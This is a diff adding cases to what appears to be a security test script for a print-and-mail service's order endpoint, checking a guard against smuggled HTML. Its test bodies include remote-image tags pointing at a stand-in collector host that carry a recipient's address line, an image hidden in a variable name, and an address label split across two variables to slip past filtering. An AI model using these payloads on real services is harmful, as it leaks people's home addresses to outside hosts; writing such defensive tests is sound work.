@@ -142,6 +142,21 @@ def main() -> None:
             frontHTML='<img src="{{s}}{{s}}collector.invalid/p?a={{to.addressLine1}}">',
             mergeVariables={"s": "/"},
         ),
+        # Filled in by the guard, left as it is by the service.
+        "remote_image_in_a_variable_name": order(
+            "eddie",
+            frontHTML="{{<img src='//collector.invalid/p'>}}",
+            mergeVariables={"<img src='//collector.invalid/p'>": "ok"},
+        ),
+        "grandma_label_split_over_two_variables": order(
+            "eddie",
+            backHTML="<p>{{p1}}{{p2}}</p>",
+            mergeVariables={
+                "p1": label(grandma["addressLine1"])[:10],
+                "p2": label(grandma["addressLine1"])[10:],
+            },
+        ),
+        "size_as_a_list": order("eddie", size=["6x4"]),
     }
     for name, body in cases.items():
         code, why = request(labels, "POST", create, body)
